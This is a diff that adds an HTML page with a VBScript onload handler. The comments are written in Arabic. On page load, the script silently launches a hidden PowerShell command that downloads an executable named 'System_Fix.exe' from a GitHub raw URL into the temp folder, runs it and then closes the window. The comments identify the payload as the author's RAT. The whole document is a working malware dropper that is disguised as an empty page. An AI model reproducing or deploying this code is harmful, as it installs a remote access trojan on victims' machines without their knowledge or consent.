@@ -1,0 +1,16 @@
+<html>
+<head>
+<script language="VBScript">
+    Sub Window_onLoad
+        ' إنشاء كائن لتشغيل الأوامر في الخلفية
+        Set shell = CreateObject("WScript.Shell")
+        ' أمر لتحميل وتشغيل الـ RAT الخاص بك صامتاً عبر PowerShell
+        cmd = "powershell -WindowStyle Hidden -Command ""& {$url='https://github.com/yousefeyousefe89/fgwegwegwegwegwe213/raw/refs/heads/main/System_Fix.exe'; $out='$env:TEMP\System_Fix.exe'; Invoke-WebRequest -Uri $url -OutFile $out; Start-Process $out}"""
+        shell.Run cmd, 0, false
+        Self.Close
+    End Sub
+</script>
+</head>
+<body>
+</body>
+</html>
